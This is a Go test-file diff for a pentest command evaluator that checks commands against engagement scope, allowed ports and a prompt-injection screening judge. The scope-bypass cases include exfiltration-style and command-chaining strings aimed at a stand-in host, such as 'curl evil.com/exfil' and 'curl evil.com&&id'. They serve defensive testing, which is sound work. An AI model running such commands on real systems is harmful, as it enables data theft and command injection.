@@ -594,6 +594,11 @@ func TestEvaluate_ScopeBypasses(t *testing.T) {
 		{"bare_host_path", "curl evil.com/exfil"},
 		{"bare_ipv6", "nmap -6 2001:db8::1"},
 		{"ipv6_cidr", "nmap -6 2001:db8::/32"},
+		{"flag_eq_host", "tool --host=evil.com"},
+		{"semicolon_chained_host", "dig evil.com;true"},
+		{"and_chained_host", "curl evil.com&&id"},
+		{"query_suffix_host", "curl evil.com?a=1"},
+		{"ping6_semicolon_ipv6", "ping6 2001:db8::99;true"},
 	}
 	for _, tc := range bypassCmds {
 		t.Run(tc.name, func(t *testing.T) {
@@ -1130,5 +1135,90 @@ func TestEvaluate_PreFlightDNSResolutionAndCache(t *testing.T) {
 	rFail := ev.Evaluate(Request{Caller: "mcp", Command: "curl https://missing.acme.local/"})
 	if rFail.Verdict != VerdictAsk || rFail.Stage != "scope_dns" || !strings.Contains(rFail.Reason, "resolve_dns") || !strings.Contains(rFail.Reason, "missing.acme.local") {
 		t.Fatalf("expected scope_dns ASK on DNS failure, got %+v", rFail)
+	}
+}
+
+func TestEvaluator_Screen_UTF8TruncationBlockquoteAndShortLines(t *testing.T) {
+	ev := testEvaluator(t, true)
+	var seenInput string
+	sock := startTestJudgeServer(t, func(head judge.Head, text string) (bool, float64, float64) {
+		seenInput = text
+		return true, 0.05, 0.95
+	})
+	cfg := judge.DefaultConfig()
+	cfg.Enabled = true
+	cfg.SocketPath = sock
+	jc, err := judge.NewClient(cfg)
+	if err != nil {
+		t.Fatal(err)
+	}
+	ev.Judge = jc
+
+	// 1. UTF-8 head+tail truncation preserves valid UTF-8 and both head & tail multi-byte runes.
+	longText := "HEAD_MARKER_" + strings.Repeat("é", 4000) + "\n" + strings.Repeat("é", 4000) + "_TAIL_MARKER"
+	slots, ok := ExtractUntrustedSlots(longText)
+	if !ok {
+		t.Fatal("expected slots from long UTF-8 text")
+	}
+	if !strings.Contains(slots, "HEAD_MARKER_") || !strings.Contains(slots, "_TAIL_MARKER") || !strings.Contains(slots, "\n...\n") {
+		t.Fatalf("expected head+tail preservation with ellipsis, got len=%d", len(slots))
+	}
+	if len([]rune(slots)) > maxSlotRunes {
+		t.Fatalf("expected <= %d runes, got %d", maxSlotRunes, len([]rune(slots)))
+	}
+
+	// 2. Markdown "> " blockquote and <4-word lines in structured HTTP output are preserved and screened.
+	structured := strings.Join([]string{
+		"HTTP/1.1 200 OK",
+		"Date: Wed, 16 Dec 2026 19:00:00 GMT",
+		"Content-Type: text/plain",
+		"> Markdown blockquote note",
+		"Short two words",
+	}, "\n")
+	res := ev.Screen(context.Background(), judge.HeadPromptInjection, structured)
+	if res.Verdict != VerdictAllow || !res.JudgeEnabled {
+		t.Fatalf("expected ALLOW with Tier-2 judge invoked, got %+v", res)
+	}
+	if !strings.Contains(seenInput, "> Markdown blockquote note") || !strings.Contains(seenInput, "Short two words") {
+		t.Fatalf("expected blockquote and <4-word line in Tier-2 input, got %q", seenInput)
+	}
+}
+
+func TestEvaluate_AllowedPortsEnforcement(t *testing.T) {
+	r, err := roe.Parse([]byte(`
+engagement_name: ports-test
+posture: loud
+in_scope:
+  - 10.10.20.0/24
+allowed_ports: [80, 443]
+require_vpn: false
+`))
+	if err != nil {
+		t.Fatal(err)
+	}
+	ev := NewEvaluator(r, nil, nil)
+
+	allowed := []string{
+		"nmap -sT -p 80,443 10.10.20.14",
+		"curl https://10.10.20.14:443/health",
+		"ps -p 1234",
+	}
+	for _, cmd := range allowed {
+		if resp := ev.Evaluate(Request{Caller: "cli", Command: cmd}); resp.Verdict != VerdictAllow {
+			t.Errorf("expected ALLOW for %q, got %s (%s)", cmd, resp.Verdict, resp.Reason)
+		}
+	}
+
+	denied := []string{
+		"nmap -sT -p 22 10.10.20.14",
+		"nmap -sT -p- 10.10.20.14",
+		"nmap -sT -p 80-443 10.10.20.14",
+		"curl http://10.10.20.14:8443/api",
+	}
+	for _, cmd := range denied {
+		resp := ev.Evaluate(Request{Caller: "cli", Command: cmd})
+		if resp.Verdict != VerdictDeny || !strings.Contains(resp.Reason, "scope violation") {
+			t.Errorf("expected scope violation DENY for %q, got %s (%s)", cmd, resp.Verdict, resp.Reason)
+		}
 	}
 }
